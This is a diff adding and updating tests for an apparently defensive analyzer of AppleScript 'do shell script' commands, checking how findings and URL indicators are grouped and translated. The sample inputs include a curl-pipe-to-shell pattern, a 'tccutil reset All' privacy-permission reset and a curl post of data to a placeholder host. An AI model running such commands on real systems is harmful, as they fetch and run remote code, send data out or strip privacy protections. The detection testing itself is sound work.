@@ -102,6 +102,27 @@ test("labels findings matched in a rendered shell command", async () => {
   assert.match(visibleText(get("findings")), /Shell command · line 2 · curl '⟨u⟩' \| sh/);
 });
 
+test("groups findings by rule and indicators by value, most severe first", async () => {
+  const get = enginePage();
+  get("source").value = 'do shell script "tccutil reset All"\ndo shell script "tccutil reset All"';
+  await get("analyze").dispatchEvent(new Event("click"));
+  const items = (id: string) => descendants(get(id)).filter(element => element.className === "item").map(visibleText);
+  const findings = items("findings");
+  assert.equal(findings.length, 2);
+  assert.match(findings[0], /^alto.*TCC.*Original · linhas 1, 2 · tccutil reset.*Comando shell · linhas 1, 2 · tccutil reset$/s);
+  assert.match(findings[1], /^médio.*Original · linhas 1, 2 · do shell script$/s);
+  get("language").value = "en";
+  get("language").dispatchEvent(new Event("change"));
+  assert.match(items("findings")[0], /Shell command · lines 1, 2 · tccutil reset/);
+  get("language").value = "pt";
+  get("language").dispatchEvent(new Event("change"));
+  get("source").value = 'do shell script "curl https://x.invalid"\ndo shell script "curl https://x.invalid"';
+  await get("analyze").dispatchEvent(new Event("click"));
+  const indicators = items("indicators");
+  assert.equal(new Set(indicators).size, indicators.length);
+  assert.ok(indicators.includes("URLOriginal · linhas 1, 2 · https://x.invalid"));
+});
+
 test("translates the new finding titles and the crypto-address indicator", async () => {
   const get = enginePage();
   get("source").value = [
@@ -127,7 +148,7 @@ test("renders the reconstructed static-list command and decoded indicator", asyn
   assert.equal(get("status").textContent, "Análise concluída");
   assert.match(get("reconstructed").textContent, /do shell script "curl --data x https:\/\/example\.invalid\/a"$/);
   assert.match(visibleText(get("transformations")), /list-index.*item 2 of cmds → curl --data x https:\/\/example\.invalid\/a/);
-  assert.match(visibleText(get("indicators")), /Reconstruído · linha 2 · https:\/\/example\.invalid\/a/);
+  assert.match(visibleText(get("indicators")), /URLOriginal · linha 1; Reconstruído · linhas 1, 2 · https:\/\/example\.invalid\/a/);
   assert.equal(get("diagnostic-section").hidden, true);
 });
 
@@ -242,7 +263,7 @@ test("labels a selected shell prefix as partial and its command indicator as rec
   await get("analyze").dispatchEvent(new Event("click"));
   assert.equal(get("status").textContent, "Análise parcial");
   assert.match(get("reconstructed").textContent, /do shell script \("curl "\) & target$/);
-  assert.match(visibleText(get("indicators")), /comandoReconstruído · linha 2 · curl/);
+  assert.match(visibleText(get("indicators")), /comandoOriginal · linha 1; Reconstruído · linhas 1, 2 · curl/);
   assert.match(visibleText(get("diagnostics")), /UNRESOLVED_DYNAMIC_SHELL_ARGUMENT/);
 });
 
